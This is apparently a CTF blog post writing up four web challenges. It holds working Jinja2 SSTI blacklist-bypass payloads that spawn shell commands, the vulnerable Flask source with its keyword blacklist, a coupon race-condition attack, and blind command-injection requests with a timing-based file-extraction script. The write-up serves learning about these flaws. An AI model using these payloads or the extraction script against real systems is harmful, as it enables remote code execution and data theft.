@@ -1,0 +1,399 @@
+---
+layout: post
+title:  "Web Challenges"
+date:   2026-11-24 01:30:00 -0400
+author: uzi
+tags: [CTF]
+permalink: /n0v4-ctf-2026-web/
+---
+* TOC
+{:toc}
+{% raw %}
+
+## Online Greeting Cards
+
+**Category**: web
+
+**Author**: admin12234
+
+**Description**: Our online greeting card studio lets you design and preview personalized cards in real time. To keep pranksters out, the developer added a strict keyword filter. Can you bypass the blacklist and uncover the secret hidden on the server?
+
+Going to the challenge site:
+
+![Alt text](/images/novaweb1.png)
+
+This makes me think of SSTI right away. I test with `{{7*'7'}}`:
+
+![Alt text](/images/novaweb2.png)
+
+This confirms Jinja2 SSTI! To bypass the blacklist like the description says, I tried this payload:
+```shell
+{{ (''['__clas'+'s__']['__mr'+'o__'][1]['__subcl'+'asses__']()[-1]('id', shell=True, stdout=-1))['comm'+'unicate']()[0] }}
+```
+
+Rendered card:
+
+![Alt text](/images/novaweb3.png)
+
+I have RCE! I ran `cat app.py` just to see how the app works:
+```python
+from flask import Flask, request, render_template, render_template_string
+
+app = Flask(__name__)
+
+BLACKLIST = [
+    "class", "mro", "subclasses", "base", "init", "globals", "builtins",
+    "import", "os", "system", "popen", "subprocess", "eval", "exec",
+    "open", "read", "write", "request", "config", "application", "self",
+    "attr", "getattr", "setattr", "format(", "chr(", "ord(",
+    "lipsum", "cycler", "joiner", "namespace", "flag",
+]
+
+
+def is_safe(payload: str) -> bool:
+    lowered = payload.lower()
+    return not any(bad in lowered for bad in BLACKLIST)
+
+
+@app.route("/", methods=["GET"])
+def index():
+    return render_template("index.html")
+
+
+@app.route("/preview", methods=["POST"])
+def preview():
+    name = request.form.get("name", "")
+    message = request.form.get("message", "")
+
+    if not is_safe(name) or not is_safe(message):
+        return render_template("result.html", error="Forbidden keyword detected!", card=None)
+
+    template = f"""
+    <div class="card">
+        <h2>Greeting card for {name}</h2>
+        <p>{message}</p>
+    </div>
+    """
+
+    try:
+        rendered = render_template_string(template)
+    except Exception as e:
+        rendered = f"<p>Error rendering card: {type(e).__name__}</p>"
+
+    return render_template("result.html", error=None, card=rendered)
+
+
+if __name__ == "__main__":
+    app.run(host="0.0.0.0", port=5000)
+```
+
+`ls /` outputs:
+```shell
+b'app\nbin\nboot\ndev\netc\nhome\nlib\nlib64\nmedia\nmnt\nopt\nproc\nroot\nrun\nsbin\nsec_d52e01d6.txt\nsrv\nsys\ntmp\nusr\nvar\n'
+```
+
+Finally I ran this:
+```shell
+{{ (''['__clas'+'s__']['__mr'+'o__'][1]['__subcl'+'asses__']()[-1]('cat /sec_d52e01d6.txt', shell=True, stdout=-1))['comm'+'unicate']()[0] }}
+```
+
+Output:
+
+![Alt text](/images/novaweb4.png)
+
+`NVR{ssti_bl4ckl1st_byp4ss_v14_attr_filter}`
+
+___
+
+## NovaMart!!!
+
+**Category**: web
+
+**Author**: zeroD
+
+**Description**: Welcome to NovaMart's biggest sale event of the year! The system has already credited $9,900 to your wallet—buy whatever you like. We plan to release a discount code next week; it can only be used... once. Well, um, it seems so, right?
+
+I went to the challenge site and entered a username. Login request:
+```http
+POST /login HTTP/2
+Host: routes-charming-lung-satin.trycloudflare.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://routes-charming-lung-satin.trycloudflare.com/
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 12
+Origin: https://routes-charming-lung-satin.trycloudflare.com
+Dnt: 1
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+username=uzi
+```
+
+Response:
+```shell
+HTTP/2 302 Found
+Date: Sat, 28 Nov 2026 02:32:42 GMT
+Content-Type: text/html; charset=utf-8
+Location: /shop
+Cf-Ray: a615f6b1ecbf939f-IAD
+Cf-Cache-Status: DYNAMIC
+Server: cloudflare
+Set-Cookie: session_token=b8d1e50f2a1fbdabacc86ec63f8b4e35; HttpOnly; Path=/
+X-Robots-Tag: none
+X-Robots-Tag: none
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/shop">/shop</a>. If not, click the link.
+```
+
+Now I am on the shop page:
+
+![Alt text](/images/novaweb5.png)
+
+In the source I found this html comment:
+```html
+<!-- ========================================= 
+DISCOUNT COUPON FOR 28/7/2026--29/7/2026 
+TODO(dev): REMEMBER TO DELETE TEST COUPON BEFORE RELEASE TO PROD!! 
+Coupon code: ILOVENVR99 
+Notice: Do not leak this outside !!! 
+========================================= -->
+```
+
+I added about 20 requests for adding the coupon code into the repeater tab in burp suite and sent them all in parallel (single packet attack):
+
+![Alt text](/images/novaweb6.png)
+
+This applied the coupon code multiple times. Then I could buy the flag:
+
+![Alt text](/images/novaweb7.png)
+
+`NVR{T0i_Th1ch_C0up0n_R4c3_C0nd1t10n!}`
+
+___
+
+## Command
+
+**Category**: web
+
+**Author**: admin12234
+
+**Description**: search user
+
+Going to the challenge site:
+
+![Alt text](/images/novaweb8.png)
+
+Initially I looked for LDAP injection but didnt find anything.
+
+After a lot of trial and error with this site I found successful blind command injection like this:
+```http
+POST / HTTP/2
+Host: supply-complete-jewish-interview.trycloudflare.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+
+username=admin'%0asleep 5%0a'
+```
+
+The `username` parameter is inserted unsanitized into a server side shell command, wrapped in single quotes. 
+
+Injecting a `'` closes that quote and a newline (`%0a`) acts as a command separator. 
+
+A WAF blocked common special characters (`;|&()$` and backticks) but single quotes and newlines were not filtered.
+
+I was able to confirm the existence of the flag file like this:
+```http
+POST / HTTP/2
+Host: supply-complete-jewish-interview.trycloudflare.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 58
+
+username=admin'%0aif test -f /flag%0athen sleep 5%0afi%0a'
+```
+
+Sanity check:
+```shell
+time curl -s -X POST https://supply-complete-jewish-interview.trycloudflare.com/ -H "Content-Type: application/x-www-form-urlencoded" --data-raw 'username=admin'"'"'%0aif grep -qP "^NVR[{]" /flag%0athen sleep 5%0afi%0a'"'"''
+
+... etc html etc ...
+
+real    0m5.926s  
+user    0m0.023s  
+sys     0m0.018s
+```
+
+After a lot more trial and error I got this script finally working with a binary search:
+```python
+import requests
+import string
+import time
+
+URL = "https://supply-complete-jewish-interview.trycloudflare.com/"
+KNOWN_PREFIX = "NVR{"
+CHARSET = string.ascii_letters + string.digits + "_}"
+SLEEP_TIME = 5
+THRESHOLD = 3
+MAX_LEN = 80
+
+def literal(s):
+    return "".join(f"[{c}]" for c in s)
+
+def check(known, candidates):
+    pattern = f"^{literal(known)}[{candidates}]"
+    payload = f"admin'%0aif grep -qP \"{pattern}\" /flag%0athen sleep {SLEEP_TIME}%0afi%0a'"
+    body = f"username={payload}"
+    start = time.time()
+    r = requests.post(URL, data=body.encode(), headers={
+        "Content-Type": "application/x-www-form-urlencoded"
+    }, timeout=15)
+    elapsed = time.time() - start
+    if "WAF Alert" in r.text:
+        print(f"WAF BLOCKED: {pattern}")
+    return elapsed > THRESHOLD
+
+def binary_search_char(known):
+    lo, hi = 0, len(CHARSET) - 1  # inclusive bounds
+    while lo < hi:
+        mid = (lo + hi) // 2
+        candidates = CHARSET[lo:mid+1]  # always non empty: lo..mid inclusive
+        if check(known, candidates):
+            hi = mid
+        else:
+            lo = mid + 1
+    # final sanity check on the single resolved character
+    if check(known, CHARSET[lo]):
+        return CHARSET[lo]
+    return None
+
+def main():
+    flag = KNOWN_PREFIX
+    print(f"Starting extraction, known prefix: {flag}")
+    while len(flag) < MAX_LEN:
+        c = binary_search_char(flag)
+        if c is None:
+            print("No matching char found :( stopping")
+            break
+        flag += c
+        print(f"Current flag: {flag}")
+        if c == "}":
+            print(f"Flag: {flag}")
+            return
+    print(f"Reached max length. Partial flag: {flag}")
+
+if __name__ == "__main__":
+    main()
+```
+
+Output:
+```shell
+python3 commandinjectionblindexfil.py  
+Starting extraction, known prefix: NVR{  
+Current flag: NVR{_  
+Current flag: NVR{_C  
+Current flag: NVR{_Ch  
+Current flag: NVR{_Cha  
+Current flag: NVR{_Cha1  
+Current flag: NVR{_Cha11  
+Current flag: NVR{_Cha113  
+Current flag: NVR{_Cha113n  
+Current flag: NVR{_Cha113ng  
+Current flag: NVR{_Cha113ng3  
+Current flag: NVR{_Cha113ng3_  
+Current flag: NVR{_Cha113ng3_I  
+Current flag: NVR{_Cha113ng3_I1  
+Current flag: NVR{_Cha113ng3_I1_  
+Current flag: NVR{_Cha113ng3_I1_3  
+Current flag: NVR{_Cha113ng3_I1_3a  
+Current flag: NVR{_Cha113ng3_I1_3as  
+Current flag: NVR{_Cha113ng3_I1_3asy  
+Current flag: NVR{_Cha113ng3_I1_3asy_  
+Current flag: NVR{_Cha113ng3_I1_3asy_}  
+Flag: NVR{_Cha113ng3_I1_3asy_}
+```
+
+`NVR{_Cha113ng3_I1_3asy_}`
+
+___
+
+## PyCafe
+
+**Category**: web
+
+**Author**: admin12234
+
+**Description**: Welcome to PyCafe! Our cozy coffee shop just launched a new web portal where customers can preview custom drink names on the menu. The owner insists the input filter is tight enough to stop any curious hackers. Can you find a way around it and read `/app/flag.txt`?
+
+Going to the challenge site:
+
+![Alt text](/images/novaweb9.png)
+
+Testing `{{7*'7'}}`:
+
+![Alt text](/images/novaweb10.png)
+
+There is Jinja2 SSTI. After a lot of testing I found that these keywords were blocked:
+- `class` (and `__class__`)
+- `mro` (and `__mro__`)
+- `subclasses` (and `__subclasses__`)
+- `globals` (and `__globals__`)
+- `builtins` (and `__builtins__`)
+- `import` (and `__import__`)
+- `os`
+- `popen`
+- `read`
+- `request`
+- `config`
+- `cycler`
+- `joiner`
+- `namespace`
+- `lipsum`
+- `flag` (and likely `cat`)
+
+Final payload:
+```shell
+{% set a=("%c"*9)|format(95,95,99,108,97,115,115,95,95) %}{% set b=("%c"*7)|format(95,95,109,114,111,95,95) %}{% set c=("%c"*14)|format(95,95,115,117,98,99,108,97,115,115,101,115,95,95) %}{% set n=("%c"*8)|format(95,95,110,97,109,101,95,95) %}{% set d=("%c"*5)|format(80,111,112,101,110) %}{% set e=("%c"*17)|format(99,97,116,32,47,97,112,112,47,102,108,97,103,46,116,120,116) %}{% set cm=("%c"*11)|format(99,111,109,109,117,110,105,99,97,116,101) %}{% for x in (''|attr(a)|attr(b))[1]|attr(c)() %}{% if x|attr(n)==d %}{{ x(e, 0-1, None, None, 0-1, None, None, (1==1), (1==1))|attr(cm)()|first }}{% endif %}{% endfor %}
+```
+
+Readable format of what executed:
+```shell
+{% for x in (''|attr('__class__')|attr('__mro__'))[1]|attr('__subclasses__')() %}
+  {% if x|attr('__name__') == 'Popen' %}
+    {{ x('cat /app/flag.txt', -1, None, None, -1, None, None, True, True)
+       |attr('communicate')()|first }}
+  {% endif %}
+{% endfor %}
+```
+
+How it worked:
+
+| Step | Expression                         | Value                                                                                                                  |
+| ---- | ---------------------------------- | ---------------------------------------------------------------------------------------------------------------------- |
+| 1    | `''`                               | the empty string `""`                                                                                                  |
+| 2    | `''\|attr('__class__')`            | `str`                                                                                                                  |
+| 3    | `str\|attr('__mro__')`             | `(str, object)`: strs MRO tuple                                                                                        |
+| 4    | `... [1]`                          | `object`: index 1 of the MRO                                                                                           |
+| 5    | `object\|attr('__subclasses__')()` | list of around 500 direct subclasses of `object` (every class in the interpreter that inherits directly from `object`) |
+| 6    | `{% for x in ... %}`               | iterate that list                                                                                                      |
+| 7    | `x\|attr('__name__') == 'Popen'`   | find the one whose name is `Popen`                                                                                     |
+| 8    | `x('cat /app/flag.txt', ...)`      | call `subprocess.Popen(...)`                                                                                           |
+| 9    | `\|attr('communicate')()`          | run the child, wait, return `(stdout_bytes, stderr_bytes)`                                                             |
+| 10   | `\|first`                          | take `stdout_bytes`                                                                                                    |
+| 11   | `{{ ... }}`                        | render the bytes and print the flag                                                                                    |
+
+![Alt text](/images/novaweb11.png)
+
+`NVR{SS1I_VERY_EASY_:))}`
+
+{% endraw %}
